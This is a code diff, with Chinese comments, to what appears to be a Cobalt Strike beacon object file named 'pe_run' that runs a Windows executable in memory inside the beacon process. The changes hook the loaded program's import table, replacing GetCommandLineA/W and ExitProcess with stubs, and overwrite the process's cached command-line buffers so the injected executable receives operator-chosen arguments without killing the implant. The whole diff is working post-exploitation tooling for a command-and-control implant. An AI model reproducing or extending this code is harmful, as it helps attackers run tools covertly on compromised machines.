@@ -39,6 +39,8 @@ DECLSPEC_IMPORT FARPROC WINAPI KERNEL32$GetProcAddress(HMODULE, LPCSTR);
 DECLSPEC_IMPORT HANDLE  WINAPI KERNEL32$CreateThread(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
 DECLSPEC_IMPORT DWORD   WINAPI KERNEL32$GetLastError(void);
 DECLSPEC_IMPORT void    WINAPI KERNEL32$ExitThread(DWORD);
+DECLSPEC_IMPORT LPWSTR  WINAPI KERNEL32$GetCommandLineW(void);
+DECLSPEC_IMPORT LPSTR   WINAPI KERNEL32$GetCommandLineA(void);
 
 // ---------------------------------------------------------------------------
 static int eqstr(const char* a, const char* b)
@@ -54,6 +56,14 @@ static void copybytes(void* dst, const void* src, unsigned n)
     const unsigned char* s = (const unsigned char*)src;
     for (unsigned i = 0; i < n; i++) d[i] = s[i];
 }
+
+// EXE 的 CRT 用 GetCommandLineA/W 拿参数；Windows 把命令行缓存在内核基里，改写 PEB 的
+// ProcessParameters->CommandLine 并不会让 GetCommandLine 返回新值（实测）。
+// 所以直接在导入表里把这两个 API 换成我们的桩，返回我们准备好的字符串。
+static char*   g_cmdA = NULL;
+static wchar_t* g_cmdW = NULL;
+static char* WINAPI GetCommandLineAStub(void) { return g_cmdA ? g_cmdA : ""; }
+static wchar_t* WINAPI GetCommandLineWStub(void) { return g_cmdW ? g_cmdW : L""; }
 
 // EXE 里 exit() 会调 ExitProcess —— 在信标进程里那会把整个 beacon 干掉。
 // 把导入表里的 ExitProcess 指到本桩，改成 ExitThread：只结束我们开的那个线程。
@@ -175,7 +185,11 @@ void go(char* args, int len)
                     thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, (LPCSTR)(names[i] & 0xFFFF));
                 } else {
                     const char* fname = (const char*)(base + (names[i] & 0x7FFFFFFF) + 2);
-                    if (eqstr(fname, "ExitProcess"))
+                    if (eqstr(fname, "GetCommandLineA") && wcmd)
+                        thunk[i] = (ULONG_PTR)GetCommandLineAStub;
+                    else if (eqstr(fname, "GetCommandLineW") && wcmd)
+                        thunk[i] = (ULONG_PTR)GetCommandLineWStub;
+                    else if (eqstr(fname, "ExitProcess"))
                         thunk[i] = (ULONG_PTR)ExitProcessStub;
                     else
                         thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, fname);
@@ -199,8 +213,21 @@ void go(char* args, int len)
         }
     }
 
-    // 5) 改写 PEB 的命令行 / ImageBase，让 EXE 里的 GetCommandLine 拿到我们的参数
+    // 5) 准备命令行缓冲（GetCommandLineA/W 的桩会返回它们）；PEB 的改写只是附带的
     if (wcmd && wlen > 2) {
+        g_cmdW = (wchar_t*)KERNEL32$VirtualAlloc(NULL, wlen + 16, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        g_cmdA = (char*)KERNEL32$VirtualAlloc(NULL, wlen + 16, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (g_cmdW) {
+            wchar_t* src = (wchar_t*)wcmd;
+            int i = 0;
+            for (; i < (int)(wlen / 2) && src[i]; i++) {
+                g_cmdW[i] = src[i];
+                if (g_cmdA) g_cmdA[i] = (src[i] < 128) ? (char)src[i] : '?';
+            }
+            g_cmdW[i] = 0;
+            if (g_cmdA) g_cmdA[i] = 0;
+        }
+
 #ifdef _WIN64
         BYTE* peb = (BYTE*)__readgsqword(0x60);
 #else
@@ -212,6 +239,26 @@ void go(char* args, int len)
         cl->Length = (USHORT)(wlen - 2);
         cl->MaximumLength = (USHORT)wlen;
         *(BYTE**)(peb + (sizeof(void*) == 8 ? 0x10 : 0x08)) = base;   // PEB->ImageBaseAddress
+        /* 实测：GetCommandLineW 返回进程启动时缓存的缓冲，改 PEB 的指针/长度无效。
+           所以把它指向的那块内存**原地覆盖**成我们的命令行（放得下才覆盖，否则截断）。 */
+        /* 同样处理 ANSI 版缓存（msvcrt 的 __getmainargs 走它） */
+        { LPSTR cura = KERNEL32$GetCommandLineA();
+          if (cura && g_cmdA) {
+              int capa = 0; while (cura[capa]) capa++;
+              int na = 0; while (g_cmdA[na]) na++;
+              int ma = (na < capa) ? na : capa;
+              for (int k = 0; k < ma; k++) cura[k] = g_cmdA[k];
+              cura[ma] = 0;
+          } }
+        { LPWSTR cur = KERNEL32$GetCommandLineW();
+          if (cur && g_cmdW) {
+              int cap = 0; while (cur[cap]) cap++;
+              int n = 0; while (g_cmdW[n]) n++;
+              int m = (n < cap) ? n : cap;
+              for (int k = 0; k < m; k++) cur[k] = g_cmdW[k];
+              cur[m] = 0;
+          } }
+
         BeaconPrintf(CALLBACK_OUTPUT, "pe_run: cmdline patched (%d bytes)\n", wlen);
     }
 
